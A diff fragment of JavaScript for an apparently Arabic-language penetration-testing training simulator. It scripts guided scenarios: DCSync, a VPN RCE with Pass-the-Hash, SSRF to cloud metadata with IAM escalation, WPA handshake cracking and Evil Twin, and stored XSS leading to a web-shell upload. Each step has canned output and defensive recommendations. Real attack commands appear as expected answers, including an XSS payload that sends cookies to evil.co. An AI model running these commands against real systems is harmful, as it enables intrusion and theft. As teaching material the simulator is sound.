+{ti:"تحقق إن كان الحساب يملك صلاحية DCSync وجرّب استخراج كل كلمات مرور الدومين",so:"secretsdump.py -just-dc CORP/svc_sql:Summer2024!@10.20.2.5",re:["^secretsdump\\.py ","-just-dc","10\\.20\\.2\\.5"],out:"krbtgt:502:aad3b435...:::\nAdministrator:500:aad3b435...:::\n(DCSync attack successful)",note:"🎉 حساب خدمة عادي يملك صلاحية Replicating Directory Changes بالخطأ — تُستخرج كل كلمات مرور الدومين دون الدخول الفعلي للـ DC (هجوم DCSync).",own:"dc",pivot:"dc"}
+];
+let ph={s:0,h:0,w:0,owned:{},pivot:"attacker"};try{Object.assign(ph,JSON.parse(localStorage.getItem("kaliPhish")||"{}"))}catch(e){}
+const phsave=()=>{try{localStorage.setItem("kaliPhish",JSON.stringify(ph))}catch(e){}};
+function phOut(s,c){const d=document.createElement("div");if(c)d.className=c;d.textContent=s;$("pterm").appendChild(d);$("pterm").scrollTop=1e9}
+function phZones(){const z={ext:[],dmz:[],int:[]};Object.entries(PHHOSTS).forEach(([k,h])=>z[h.zone].push(k));
+$("pzones").innerHTML="";["ext","dmz","int"].forEach((zn,i)=>{const zd=document.createElement("div");zd.className="zone";zd.innerHTML="<h4>"+PHZN[zn]+"</h4>";
+z[zn].forEach(k=>{const h=PHHOSTS[k];const owned=!!ph.owned[k];const piv=ph.pivot==k;const d=document.createElement("div");d.className="host"+(owned?" owned":"")+(piv?" pivot":"");d.innerHTML=h.ic+"<small>"+h.ip+"</small><small>"+h.lbl+"</small>"+(owned?"<div class='otag'>ACCESS GAINED</div>":"");zd.appendChild(d)});
+$("pzones").appendChild(zd);if(i<2){const a=document.createElement("div");a.className="zarrow";a.textContent="➡";$("pzones").appendChild(a)}})}
+function phLoad(){phZones();$("ppivot").textContent="📍 نقطة ارتكازك الحالية: "+PHHOSTS[ph.pivot].lbl+" ("+PHHOSTS[ph.pivot].ip+")";$("prep").innerHTML="";
+if(ph.s>=PHSTEPS.length){$("ptk").innerHTML="<b>✅ تم اختراق الدومين كاملاً عبر التصيد الاحتيالي!</b> جرّب أيضاً: GetNPUsers.py (AS-REP Roasting)، mimikatz kerberos::golden (Golden Ticket)، psexec.py -k (Pass-the-Ticket).";const bz=ph.bonus||{};const bl=[];if(bz.asrep)bl.push("AS-REP Roasting ✅");if(bz.golden)bl.push("Golden Ticket ✅");if(bz.ptt)bl.push("Pass-the-Ticket ✅");$("prep").innerHTML="<b>مسار الهجوم: مهاجم ➡ محطة موظف (تصيد) ➡ SQL Server (Kerberoasting) ➡ Domain Controller (DCSync)</b>"+(bl.length?"<br><b>تقنيات AD متقدمة مُنفَّذة:</b> "+bl.join(" — "):"")+"<br><b>ATT&CK:</b> T1566 تصيد ← T1558.003 Kerberoasting ← T1003.006 DCSync<br><b>النتيجة: "+Math.max(0,100-5*ph.h-5*ph.w)+"/100</b><br><b>توصية:</b> تدريب الموظفين ضد التصيد، مراقبة طلبات TGS غير المعتادة، ومنع صلاحيات Replication عن حسابات الخدمة، وتدوير كلمة مرور krbtgt دورياً.";renderQuiz("pqz","phq",PQ,ph,phsave);return}
+$("ptk").innerHTML="<b>المرحلة "+(ph.s+1)+"/"+PHSTEPS.length+":</b> "+PHSTEPS[ph.s].ti}
+function phRun(){const raw=$("pcmd").value.trim();if(!raw)return;$("pcmd").value="";recordHistory("pcmd",raw);phOut(PHHOSTS[ph.pivot].prompt+raw,"pr");
+const c=raw.toLowerCase().replace(/\s+/g," ");
+if(c=="clear"){$("pterm").innerHTML="";return}
+if(c=="hint"){ph.h++;phsave();phOut("💡 "+(ph.s<PHSTEPS.length?PHSTEPS[ph.s].so:"اكتمل السيناريو"),"in");return}
+if(ph.s>=PHSTEPS.length){
+if(/^getnpusers\.py /.test(c)&&/corp\//.test(c)&&/-no-pass/.test(c)){if(!ph.bonus)ph.bonus={};ph.bonus.asrep=1;phsave();phOut("$krb5asrep$23$old.service@CORP.LOCAL:...[truncated]\n(حساب old.service لا يملك Pre-Authentication)");phOut("📘 AS-REP Roasting: أي حساب بدون Pre-Authentication يمكن طلب تذكرته وكسرها دون أي بيانات اعتماد مسبقة إطلاقاً.","nt");return}
+if(/^mimikatz /.test(c)&&/kerberos::golden/.test(c)&&/krbtgt/.test(c)&&/\/ptt/.test(c)){if(!ph.bonus)ph.bonus={};ph.bonus.golden=1;phsave();phOut("[+] Golden ticket for 'fakeadmin @ CORP.LOCAL' successfully submitted for current session");phOut("📘 Golden Ticket: باستخدام hash حساب krbtgt (استخرجته عبر DCSync) يمكن انتحال أي مستخدم في الدومين — حتى لو غُيّرت كل كلمات المرور لاحقاً، إلا كلمة مرور krbtgt نفسه.","nt");return}
+if(/^psexec\.py /.test(c)&&/-k/.test(c)&&/fakeadmin/.test(c)&&/10\.20\.2\.5/.test(c)){if(!ph.bonus||!ph.bonus.golden){phOut("❌ تحتاج Golden Ticket نشطة أولاً (mimikatz kerberos::golden ... /ptt)","er");return}ph.bonus.ptt=1;phsave();phOut("C:\\Windows\\system32> (session via Kerberos ticket, no password used)");phOut("📘 Pass-the-Ticket: دخول بدون كلمة مرور إطلاقاً، فقط عبر تذكرة Kerberos صالحة — يصعب كشفه بأدوات تعتمد على رصد محاولات كلمات المرور.","nt");return}
+phOut("تم اختراق الدومين بالكامل. تقنيات إضافية متاحة: GetNPUsers.py (AS-REP Roasting)، mimikatz kerberos::golden (Golden Ticket)، psexec.py -k (Pass-the-Ticket).","er");return}
+const st=PHSTEPS[ph.s];
+if(st.re.every(p=>new RegExp(p,"i").test(c))){phOut(st.out);if(st.note)phOut("📘 "+st.note,"nt");if(st.own){ph.owned[st.own]=1}if(st.pivot)ph.pivot=st.pivot;ph.s++;phsave();phLoad();if(st.own)phOut("🚨⚡ تم اختراق "+PHHOSTS[st.own].lbl+" بنجاح!","er")}
+else{ph.w++;phsave();phOut("[محاكاة] الأمر لا يطابق هذه المرحلة. جرّب hint.","er");if(ph.w%3==0)phOut("🐧 يبدو أن الأمر يحتاج مراجعة — راجع أساسيات الطرفية في غرفة «تعلّم Linux» من صفحة الغرف.","nt")}}
+$("pcmd").addEventListener("keydown",e=>{if(e.key=="Enter")phRun()});
+$("pgo").onclick=phRun;$("phb").onclick=()=>{$("pcmd").focus();ph.h++;phsave();phOut("💡 "+(ph.s<PHSTEPS.length?hintLevel(PHSTEPS[ph.s].so,ph.h):"اكتمل السيناريو"),"in")};$("pcl").onclick=()=>{$("pterm").innerHTML=""};
+
+
+
+// ===== Scenario C: Vulnerable edge VPN appliance -> foothold inside LAN -> Pass-the-Hash spread =====
+const VPHOSTS={
+attacker:{ic:"🧑‍💻",lbl:"مهاجم",ip:"192.168.50.7",zone:"ext",prompt:"attacker$ "},
+vpn:{ic:"🧱",lbl:"بوابة VPN",ip:"203.0.113.50",zone:"dmz",prompt:"root@vpn-gw:~# "},
+ws1:{ic:"💻",lbl:"محطة 1",ip:"10.30.1.21",zone:"int",prompt:"administrator@PC01 C:\\> "},
+ws2:{ic:"💻",lbl:"محطة 2",ip:"10.30.1.22",zone:"int",prompt:"administrator@PC02 C:\\> "},
+files:{ic:"🗄️",lbl:"خادم الملفات",ip:"10.30.1.30",zone:"int",prompt:"administrator@FILES C:\\> "}
+};
+const VPZN={ext:"🌐 الإنترنت",dmz:"🧱 بوابة VPN الحافة",int:"🏢 الشبكة الداخلية (LAN)"};
+const VPSTEPS=[
+{ti:"امسح بوابة VPN المكشوفة للإنترنت (nmap -sV -p443)",so:"nmap -sV -p443 203.0.113.50",re:["^nmap ","-sv","-p ?443","203\\.0\\.113\\.50"],out:"443/tcp open ssl/https  SSL-VPN Appliance v6.0.4 (outdated)",note:"إصدار قديم من بوابة VPN غالباً ما يحمل ثغرات معروفة منشورة علناً."},
+{ti:"ابحث عن ثغرة معروفة لهذا الإصدار (searchsploit)",so:"searchsploit SSL-VPN 6.0.4",re:["^searchsploit ","ssl-vpn","6\\.0\\.4"],out:"SSL-VPN Appliance 6.0.4 - Pre-Auth RCE (CVE-2023-XXXXX)",note:"ثغرة تنفيذ كود عن بعد قبل المصادقة — خطيرة لأنها لا تحتاج حساب مستخدم."},
+{ti:"شغّل msfconsole",so:"msfconsole",re:["^msfconsole$"],out:"msf6 >",note:""},
+{ti:"اختر موديول الثغرة",so:"use exploit/linux/http/sslvpn_preauth_rce",re:["^use exploit\\/linux\\/http\\/sslvpn_preauth_rce$"],out:"msf6 exploit(sslvpn_preauth_rce) >",note:""},
+{ti:"حدّد الهدف (set RHOSTS)",so:"set RHOSTS 203.0.113.50",re:["^set rhosts 203\\.0\\.113\\.50$"],out:"RHOSTS => 203.0.113.50",note:""},
+{ti:"نفّذ الاستغلال (run)",so:"run",re:["^(run|exploit)$"],out:"[+] Target is vulnerable\n[*] Sending exploit...\n[*] Command shell session opened (203.0.113.50)",note:"بوابة VPN غالباً متصلة مباشرة بالشبكة الداخلية — اختراقها يتجاوز جدار الحماية بالكامل دون المرور بـ DMZ تطبيقات الويب.",own:"vpn",pivot:"vpn"},
+{ti:"ابحث عن بيانات اعتماد مخزّنة محلياً على البوابة (mimikatz)",so:"mimikatz sekurlsa::logonpasswords",re:["^mimikatz ","sekurlsa::logonpasswords"],out:"Administrator  NTLM: 8846f7eaee8fb117ad06bdd830b7586c",note:"تجزئة NTLM لحساب Administrator المحلي — قد تتكرر على أجهزة أخرى بالشبكة."},
+{ti:"اختبر هذا الـ hash على الشبكة الداخلية دون كسره (Pass-the-Hash)",so:"crackmapexec smb 10.30.1.0/24 -u administrator -H 8846f7eaee8fb117ad06bdd830b7586c",re:["^crackmapexec ","smb","10\\.30\\.1\\.0\\/24","-u administrator","-h 8846f7eaee8fb117ad06bdd830b7586c"],out:"10.30.1.21  [+] Pwn3d!\n10.30.1.22  [+] Pwn3d!\n10.30.1.30  [+] Pwn3d!",note:"⚠️ ثلاثة أجهزة تقبل نفس كلمة مرور المسؤول المحلي — هذا بالضبط ما يسمح لبرامج الفدية (Ransomware) بالانتشار بسرعة داخل الشبكات."},
+{ti:"ادخل لمحطة العمل الأولى عبر الـ hash (psexec.py)",so:"psexec.py -hashes :8846f7eaee8fb117ad06bdd830b7586c administrator@10.30.1.21",re:["^psexec\\.py ","-hashes","10\\.30\\.1\\.21"],out:"C:\\Windows\\system32> ",note:"",own:"ws1"},
+{ti:"ادخل لخادم الملفات عبر نفس الـ hash",so:"psexec.py -hashes :8846f7eaee8fb117ad06bdd830b7586c administrator@10.30.1.30",re:["^psexec\\.py ","-hashes","10\\.30\\.1\\.30"],out:"C:\\Windows\\system32> ",note:"🎉 أربعة أجهزة مخترقة انطلاقاً من ثغرة واحدة في بوابة الحافة + إعادة استخدام كلمة مرور محلية واحدة.",own:"files"}
+];
+let vp={s:0,h:0,w:0,owned:{},pivot:"attacker"};try{Object.assign(vp,JSON.parse(localStorage.getItem("kaliVpn")||"{}"))}catch(e){}
+const vpsave=()=>{try{localStorage.setItem("kaliVpn",JSON.stringify(vp))}catch(e){}};
+function vpOut(s,c){const d=document.createElement("div");if(c)d.className=c;d.textContent=s;$("vterm").appendChild(d);$("vterm").scrollTop=1e9}
+function vpZones(){const z={ext:[],dmz:[],int:[]};Object.entries(VPHOSTS).forEach(([k,h])=>z[h.zone].push(k));
+$("vzones").innerHTML="";["ext","dmz","int"].forEach((zn,i)=>{const zd=document.createElement("div");zd.className="zone";zd.innerHTML="<h4>"+VPZN[zn]+"</h4>";
+z[zn].forEach(k=>{const h=VPHOSTS[k];const owned=!!vp.owned[k];const piv=vp.pivot==k;const d=document.createElement("div");d.className="host"+(owned?" owned":"")+(piv?" pivot":"");d.innerHTML=h.ic+"<small>"+h.ip+"</small><small>"+h.lbl+"</small>"+(owned?"<div class='otag'>ACCESS GAINED</div>":"");zd.appendChild(d)});
+$("vzones").appendChild(zd);if(i<2){const a=document.createElement("div");a.className="zarrow";a.textContent="➡";$("vzones").appendChild(a)}})}
+function vpLoad(){vpZones();$("vpivot").textContent="📍 نقطة ارتكازك الحالية: "+VPHOSTS[vp.pivot].lbl+" ("+VPHOSTS[vp.pivot].ip+")";$("vrep").innerHTML="";
+if(vp.s>=VPSTEPS.length){$("vtk").innerHTML="<b>✅ تم اختراق الشبكة بالكامل عبر ثغرة بوابة VPN!</b>";$("vrep").innerHTML="<b>مسار الهجوم: مهاجم ➡ بوابة VPN (N-day) ➡ محطتا عمل + خادم ملفات (Pass-the-Hash)</b><br><b>ATT&CK:</b> T1190 ← T1003 ← T1550.002 Pass-the-Hash<br><b>النتيجة: "+Math.max(0,100-5*vp.h-5*vp.w)+"/100</b><br><b>توصية:</b> تحديث أجهزة الحافة فوراً عند صدور تصحيحات، واستخدام LAPS لكلمات مرور محلية فريدة لكل جهاز بدل كلمة واحدة مشتركة.";renderQuiz("vqz","vq",VQ,vp,vpsave);return}
+$("vtk").innerHTML="<b>المرحلة "+(vp.s+1)+"/"+VPSTEPS.length+":</b> "+VPSTEPS[vp.s].ti}
+function vpRun(){const raw=$("vcmd").value.trim();if(!raw)return;$("vcmd").value="";recordHistory("vcmd",raw);vpOut(VPHOSTS[vp.pivot].prompt+raw,"pr");
+const c=raw.toLowerCase().replace(/\s+/g," ");
+if(c=="clear"){$("vterm").innerHTML="";return}
+if(c=="hint"){vp.h++;vpsave();vpOut("💡 "+(vp.s<VPSTEPS.length?VPSTEPS[vp.s].so:"اكتمل السيناريو"),"in");return}
+if(vp.s>=VPSTEPS.length){vpOut("تم اختراق الشبكة بالكامل. لا توجد خطوات أخرى.","er");return}
+const st=VPSTEPS[vp.s];
+if(st.re.every(p=>new RegExp(p,"i").test(c))){vpOut(st.out);if(st.note)vpOut("📘 "+st.note,"nt");if(st.own){vp.owned[st.own]=1}if(st.pivot)vp.pivot=st.pivot;vp.s++;vpsave();vpLoad();if(st.own)vpOut("🚨⚡ تم اختراق "+VPHOSTS[st.own].lbl+" بنجاح!","er")}
+else{vp.w++;vpsave();vpOut("[محاكاة] الأمر لا يطابق هذه المرحلة. جرّب hint.","er");if(vp.w%3==0)vpOut("🐧 يبدو أن الأمر يحتاج مراجعة — راجع أساسيات الطرفية في غرفة «تعلّم Linux» من صفحة الغرف.","nt")}}
+$("vcmd").addEventListener("keydown",e=>{if(e.key=="Enter")vpRun()});
+$("vgo").onclick=vpRun;$("vhb").onclick=()=>{$("vcmd").focus();vp.h++;vpsave();vpOut("💡 "+(vp.s<VPSTEPS.length?hintLevel(VPSTEPS[vp.s].so,vp.h):"اكتمل السيناريو"),"in")};$("vcl").onclick=()=>{$("vterm").innerHTML=""};
+
+
+
+// ===== Scenario D: Cloud - SSRF -> instance metadata -> IAM privilege escalation =====
+const CLHOSTS={
+attacker:{ic:"🧑‍💻",lbl:"مهاجم",ip:"203.0.113.9",zone:"ext",prompt:"attacker$ "},
+ec2:{ic:"☁️",lbl:"EC2 - خادم التطبيق",ip:"203.0.113.80",zone:"dmz",prompt:"app@ec2$ "},
+iam:{ic:"🔑",lbl:"IAM Role (app-role)",ip:"arn:aws:iam::...:role/app-role",zone:"int",prompt:"aws$ "},
+s3:{ic:"🪣",lbl:"S3 Bucket",ip:"corp-backups-2024",zone:"int",prompt:"aws$ "}
+};
+const CLZN={ext:"🌐 الإنترنت",dmz:"☁️ التطبيق السحابي",int:"🏢 حساب AWS الداخلي"};
+const CLSTEPS=[
+{ti:"اختبر ميزة جلب الروابط في التطبيق (SSRF محتمل)",so:"curl 'http://app.corp-cloud.com/fetch?url=http://example.com'",re:["^curl ","fetch\\?url=","example\\.com"],out:"<html>Example Domain</html>",note:"الميزة تجلب أي رابط تمرره لها دون تحقق — قابلة للاستغلال لقراءة موارد داخلية (SSRF)."},
+{ti:"استغل SSRF للوصول لخدمة البيانات الوصفية (Instance Metadata)",so:"curl 'http://app.corp-cloud.com/fetch?url=http://169.254.169.254/latest/meta-data/iam/security-credentials/'",re:["^curl ","fetch\\?url=","169\\.254\\.169\\.254","security-credentials"],out:"app-role",note:"169.254.169.254 عنوان داخلي خاص يوفره كل مزوّد سحابي (AWS/Azure/GCP) لجلب هوية الخادم وصلاحياته.",own:"ec2",pivot:"ec2"},
+{ti:"اجلب بيانات الاعتماد المؤقتة الكاملة لهذا الدور",so:"curl 'http://app.corp-cloud.com/fetch?url=http://169.254.169.254/latest/meta-data/iam/security-credentials/app-role'",re:["^curl ","security-credentials\\/app-role"],out:'{"AccessKeyId":"ASIA...","SecretAccessKey":"wJalr...","Token":"IQoJ..."}',note:"بيانات اعتماد AWS صالحة مؤقتاً — تُستخدم مباشرة في aws-cli دون أي مصادقة إضافية."},
+{ti:"فعّل بيانات الاعتماد المسروقة وتحقق من الهوية",so:"aws sts get-caller-identity",re:["^aws sts get-caller-identity$"],out:"Arn: arn:aws:sts::123456789012:assumed-role/app-role/i-0abc123",note:""},
+{ti:"اسرد صلاحيات هذا الدور",so:"aws iam list-attached-role-policies --role-name app-role",re:["^aws iam list-attached-role-policies","app-role"],out:"PolicyName: S3FullAccess\nPolicyName: IAMLimitedWrite",note:"صلاحية IAMLimitedWrite قد تسمح بإلحاق سياسة جديدة بالدور نفسه — تصعيد صلاحيات سحابي كلاسيكي."},
+{ti:"ألحق سياسة Administrator بالدور (تصعيد صلاحيات)",so:"aws iam attach-role-policy --role-name app-role --policy-arn arn:aws:iam::aws:policy/AdministratorAccess",re:["^aws iam attach-role-policy","app-role","administratoraccess"],out:"(success, no output)",note:"الدور يملك الآن صلاحيات Admin كاملة على كل حساب AWS.",own:"iam",pivot:"iam"},
+{ti:"اسرد كل محتويات نسخ الشركة الاحتياطية على S3",so:"aws s3 ls s3://corp-backups-2024 --recursive",re:["^aws s3 ls","corp-backups-2024","--recursive"],out:"database_dump.sql\ncustomer_pii.csv\n.env (أسرار إضافية)",note:"🎉 وصول كامل لكل نسخ الشركة الاحتياطية — بما فيها بيانات عملاء حساسة، بدءاً من ثغرة SSRF واحدة فقط.",own:"s3"}
+];
+let cl={s:0,h:0,w:0,owned:{},pivot:"attacker"};try{Object.assign(cl,JSON.parse(localStorage.getItem("kaliCloud")||"{}"))}catch(e){}
+const clsave=()=>{try{localStorage.setItem("kaliCloud",JSON.stringify(cl))}catch(e){}};
+function clOut(s,c){const d=document.createElement("div");if(c)d.className=c;d.textContent=s;$("clterm").appendChild(d);$("clterm").scrollTop=1e9}
+function clZones(){const z={ext:[],dmz:[],int:[]};Object.entries(CLHOSTS).forEach(([k,h])=>z[h.zone].push(k));
+$("clzones").innerHTML="";["ext","dmz","int"].forEach((zn,i)=>{const zd=document.createElement("div");zd.className="zone";zd.innerHTML="<h4>"+CLZN[zn]+"</h4>";
+z[zn].forEach(k=>{const h=CLHOSTS[k];const owned=!!cl.owned[k];const piv=cl.pivot==k;const d=document.createElement("div");d.className="host"+(owned?" owned":"")+(piv?" pivot":"");d.innerHTML=h.ic+"<small>"+h.ip+"</small><small>"+h.lbl+"</small>"+(owned?"<div class='otag'>ACCESS GAINED</div>":"");zd.appendChild(d)});
+$("clzones").appendChild(zd);if(i<2){const a=document.createElement("div");a.className="zarrow";a.textContent="➡";$("clzones").appendChild(a)}})}
+function clLoad(){clZones();$("clpivot").textContent="📍 نقطة ارتكازك الحالية: "+CLHOSTS[cl.pivot].lbl;$("clrep").innerHTML="";
+if(cl.s>=CLSTEPS.length){$("cltk").innerHTML="<b>✅ تم اختراق حساب AWS بالكامل عبر SSRF واحدة!</b>";$("clrep").innerHTML="<b>مسار الهجوم: مهاجم ➡ SSRF ➡ سرقة بيانات IAM المؤقتة ➡ تصعيد صلاحيات ➡ S3 الكامل</b><br><b>ATT&CK:</b> T1190 ← T1552.005 بيانات اعتماد السحابة ← T1078.004<br><b>النتيجة: "+Math.max(0,100-5*cl.h-5*cl.w)+"/100</b><br><b>توصية:</b> فرض IMDSv2 (يتطلب توكن)، تطبيق مبدأ أقل الصلاحيات على أدوار IAM، والتحقق من الروابط (allow-list) لمنع SSRF.";renderQuiz("clqz","clq",CLQ,cl,clsave);return}
+$("cltk").innerHTML="<b>الخطوة "+(cl.s+1)+"/"+CLSTEPS.length+":</b> "+CLSTEPS[cl.s].ti}
+function clRun(){const raw=$("clcmd").value.trim();if(!raw)return;$("clcmd").value="";recordHistory("clcmd",raw);clOut(CLHOSTS[cl.pivot].prompt+raw,"pr");
+const c=raw.toLowerCase().replace(/\s+/g," ");
+if(c=="clear"){$("clterm").innerHTML="";return}
+if(c=="hint"){cl.h++;clsave();clOut("💡 "+(cl.s<CLSTEPS.length?CLSTEPS[cl.s].so:"اكتمل السيناريو"),"in");return}
+if(cl.s>=CLSTEPS.length){clOut("تم اختراق الحساب بالكامل. لا توجد خطوات أخرى.","er");return}
+const st=CLSTEPS[cl.s];
+if(st.re.every(p=>new RegExp(p,"i").test(c))){clOut(st.out);if(st.note)clOut("📘 "+st.note,"nt");if(st.own){cl.owned[st.own]=1}if(st.pivot)cl.pivot=st.pivot;cl.s++;clsave();clLoad();if(st.own)clOut("🚨⚡ تم اختراق "+CLHOSTS[st.own].lbl+" بنجاح!","er")}
+else{cl.w++;clsave();clOut("[محاكاة] الأمر لا يطابق هذه المرحلة. جرّب hint.","er");if(cl.w%3==0)clOut("🐧 يبدو أن الأمر يحتاج مراجعة — راجع أساسيات الطرفية في غرفة «تعلّم Linux» من صفحة الغرف.","nt")}}
+$("clcmd").addEventListener("keydown",e=>{if(e.key=="Enter")clRun()});
+$("clgo").onclick=clRun;$("clhb").onclick=()=>{$("clcmd").focus();cl.h++;clsave();clOut("💡 "+(cl.s<CLSTEPS.length?hintLevel(CLSTEPS[cl.s].so,cl.h):"اكتمل السيناريو"),"in")};$("clcl").onclick=()=>{$("clterm").innerHTML=""};
+
+
+
+// ===== Scenario E: Wireless - deauth + handshake capture + offline crack (+ Evil Twin shortcut) =====
+const WLHOSTS={
+attacker:{ic:"🧑‍💻",lbl:"مهاجم (wlan0)",ip:"wlan0",zone:"ext",prompt:"attacker$ "},
+ap:{ic:"📶",lbl:"نقطة وصول Corp-Guest",ip:"AA:BB:CC:11:22:33",zone:"tgt",prompt:"attacker$ "},
+client:{ic:"📱",lbl:"جهاز ضحية متصل",ip:"DD:EE:FF:44:55:66",zone:"tgt",prompt:"attacker$ "}
+};
+const WLZN={ext:"🧑‍💻 جهازك",tgt:"📡 الشبكة المستهدفة"};
+const WLSTEPS=[
+{ti:"فعّل وضع المراقبة على كرت الشبكة اللاسلكي",so:"airmon-ng start wlan0",re:["^airmon-ng start wlan0$"],out:"monitor mode enabled on wlan0mon",note:""},
+{ti:"ابحث عن الشبكات القريبة وأجهزتها المتصلة",so:"airodump-ng wlan0mon",re:["^airodump-ng wlan0mon$"],out:"BSSID AA:BB:CC:11:22:33  CH 6  ESSID Corp-Guest\nSTATION DD:EE:FF:44:55:66 (connected)",note:"رصدنا جهازاً متصلاً فعلياً — يمكن استغلال اتصاله لإجباره على إعادة المصافحة (Handshake)."},
+{ti:"استهدف هذه الشبكة تحديداً والتقط حركتها (-c القناة --bssid)",so:"airodump-ng -c 6 --bssid AA:BB:CC:11:22:33 -w capture wlan0mon",re:["^airodump-ng ","-c 6","aa:bb:cc:11:22:33","-w capture"],out:"CH 6 ][ WPA handshake: (في انتظار الالتقاط...)",note:""},
+{ti:"أجبر الجهاز المتصل على إعادة الاتصال (هجوم Deauth) لالتقاط Handshake",so:"aireplay-ng --deauth 10 -a AA:BB:CC:11:22:33 -c DD:EE:FF:44:55:66 wlan0mon",re:["^aireplay-ng ","--deauth","aa:bb:cc:11:22:33","dd:ee:ff:44:55:66"],out:"Sending 10 deauth packets...\n[+] WPA handshake: AA:BB:CC:11:22:33 captured",note:"قطع الاتصال القسري يجبر الجهاز على إعادة تبادل مفاتيح WPA — وهذا ما يلتقطه المهاجم.",own:"client"},
+{ti:"اكسر كلمة مرور الشبكة من الـ Handshake الملتقط (دون اتصال)",so:"aircrack-ng -w rockyou.txt capture-01.cap",re:["^aircrack-ng ","-w rockyou\\.txt","capture-01\\.cap"],out:"[00:00:42] 48213 keys tested\nKEY FOUND! [ Welcome2024 ]",note:"🎉 كلمة مرور الشبكة مكشوفة الآن — يمكن الاتصال بها كجهاز عادي موثوق.",own:"ap"}
+];
+let wl={s:0,h:0,w:0,owned:{},done:false};try{Object.assign(wl,JSON.parse(localStorage.getItem("kaliWifi")||"{}"))}catch(e){}
+const wlsave=()=>{try{localStorage.setItem("kaliWifi",JSON.stringify(wl))}catch(e){}};
+function wlOut(s,c){const d=document.createElement("div");if(c)d.className=c;d.textContent=s;$("wlterm").appendChild(d);$("wlterm").scrollTop=1e9}
+function wlZones(){const z={ext:[],tgt:[]};Object.entries(WLHOSTS).forEach(([k,h])=>z[h.zone].push(k));
+$("wlzones").innerHTML="";["ext","tgt"].forEach((zn,i)=>{const zd=document.createElement("div");zd.className="zone";zd.innerHTML="<h4>"+WLZN[zn]+"</h4>";
+z[zn].forEach(k=>{const h=WLHOSTS[k];const owned=!!wl.owned[k];const d=document.createElement("div");d.className="host"+(owned?" owned":"");d.innerHTML=h.ic+"<small>"+h.ip+"</small><small>"+h.lbl+"</small>"+(owned?"<div class='otag'>PWNED</div>":"");zd.appendChild(d)});
+$("wlzones").appendChild(zd);if(i<1){const a=document.createElement("div");a.className="zarrow";a.textContent="➡";$("wlzones").appendChild(a)}})}
+function wlLoad(){wlZones();$("wlrep").innerHTML="";
+if(wl.done||wl.s>=WLSTEPS.length){$("wltk").innerHTML="<b>✅ تم كسر الشبكة اللاسلكية بنجاح!</b>";$("wlrep").innerHTML="<b>ATT&CK:</b> T1110.004 ← T1557.004 Evil Twin<br><b>النتيجة: "+Math.max(0,100-5*wl.h-5*wl.w)+"/100</b><br><b>توصية:</b> استخدام WPA3 الذي يمنع هجمات Deauth التقليدية، وكلمة مرور طويلة عشوائية، ومراقبة إطارات إلغاء المصادقة المتكررة.";renderQuiz("wlqz","wlq",WLQ,wl,wlsave);return}
+$("wltk").innerHTML="<b>الخطوة "+(wl.s+1)+"/"+WLSTEPS.length+":</b> "+WLSTEPS[wl.s].ti}
+function wlRun(){const raw=$("wlcmd").value.trim();if(!raw)return;$("wlcmd").value="";recordHistory("wlcmd",raw);wlOut("attacker$ "+raw,"pr");
+const c=raw.toLowerCase().replace(/\s+/g," ");
+if(c=="clear"){$("wlterm").innerHTML="";return}
+if(wl.done||wl.s>=WLSTEPS.length){wlOut("تم اختراق الشبكة بالفعل.","er");return}
+if(c=="hint"){wl.h++;wlsave();wlOut("💡 "+WLSTEPS[wl.s].so,"in");return}
+if(/^airbase-ng /.test(c)&&/-e corp-guest/.test(c)&&wl.s>=1){wl.owned.ap=1;wl.owned.client=1;wl.done=true;wlsave();wlOut("[*] Fake AP 'Corp-Guest' started\n[+] Victim connected and submitted password: Welcome2024");wlOut("📘 مسار بديل: Evil Twin — نقطة وصول مزيفة بنفس الاسم تخدع الضحية ليُدخل كلمة المرور مباشرة، دون أي كسر أو Deauth.","nt");wlLoad();return}
+const st=WLSTEPS[wl.s];
+if(st.re.every(p=>new RegExp(p,"i").test(c))){wlOut(st.out);if(st.note)wlOut("📘 "+st.note,"nt");if(st.own)wl.owned[st.own]=1;wl.s++;wlsave();wlLoad()}
+else{wl.w++;wlsave();wlOut("[محاكاة] الأمر لا يطابق هذه المرحلة. جرّب hint.","er");if(wl.w%3==0)wlOut("🐧 يبدو أن الأمر يحتاج مراجعة — راجع أساسيات الطرفية في غرفة «تعلّم Linux» من صفحة الغرف.","nt")}}
+$("wlcmd").addEventListener("keydown",e=>{if(e.key=="Enter")wlRun()});
+$("wlgo").onclick=wlRun;$("wlhb").onclick=()=>{$("wlcmd").focus();wl.h++;wlsave();wlOut("💡 "+(wl.s<WLSTEPS.length?hintLevel(WLSTEPS[wl.s].so,wl.h):"اكتمل السيناريو"),"in")};$("wlcl").onclick=()=>{$("wlterm").innerHTML=""};
+
+
+
+// ===== Scenario F: Web app depth - stored XSS -> session hijack -> IDOR -> upload RCE =====
+const WASTEPS=[
+{ti:"اكتشف ثغرة XSS مخزّنة في حقل التعليقات",so:'curl -X POST http://10.40.1.10/comments -d "text=<script>fetch(\'//evil.co/steal?c=\'+document.cookie)<\/script>"',re:["^curl ","-x post","comments","<script>"],out:"Comment posted successfully",note:"الكود سيُنفَّذ في متصفح أي مستخدم يفتح صفحة التعليقات — بما فيه المدير."},
+{ti:"انتظر حتى يفتح المدير الصفحة وتصلك جلسته المسروقة (مستمع)",so:"nc -lvnp 8080",re:["^nc ","-lvnp 8080"],out:"GET /steal?c=session=ADMIN_9f8e7d HTTP/1.1\n[+] Connection from victim received",note:"سرقة كوكي الجلسة (Session Hijacking) تمنح انتحال هوية المدير دون معرفة كلمة مروره إطلاقاً."},
+{ti:"استخدم جلسة المدير المسروقة للدخول للوحة التحكم",so:"curl -H 'Cookie: session=ADMIN_9f8e7d' http://10.40.1.10/admin",re:["^curl ","cookie: session=admin_9f8e7d","\\/admin"],out:"<h1>Admin Dashboard</h1>\nWelcome, admin",note:""},
+{ti:"اختبر IDOR بتغيير رقم المستخدم في الرابط",so:"curl -H 'Cookie: session=ADMIN_9f8e7d' http://10.40.1.10/api/user?id=1",re:["^curl ","cookie: session=admin_9f8e7d","\\/api\\/user\\?id=1"],out:'{"id":1,"name":"superadmin","ssn":"xxx-xx-1234","role":"owner"}',note:"لا تحقق من صلاحية الوصول لهذا المعرّف تحديداً — يمكن تعداد كل المستخدمين بتغيير id فقط (IDOR)."},
+{ti:"ارفع ويب شل متجاوزاً فلترة الامتداد (.phtml بدل .php)",so:'curl -F "file=@shell.phtml" http://10.40.1.10/upload',re:["^curl ","-f","shell\\.phtml","\\/upload"],out:"File uploaded: /uploads/shell.phtml",note:"الفلترة تمنع .php فقط، لكن .phtml يُفسَّر كـPHP أيضاً على إعدادات Apache الافتراضية — تجاوز كلاسيكي.",own:"app"},
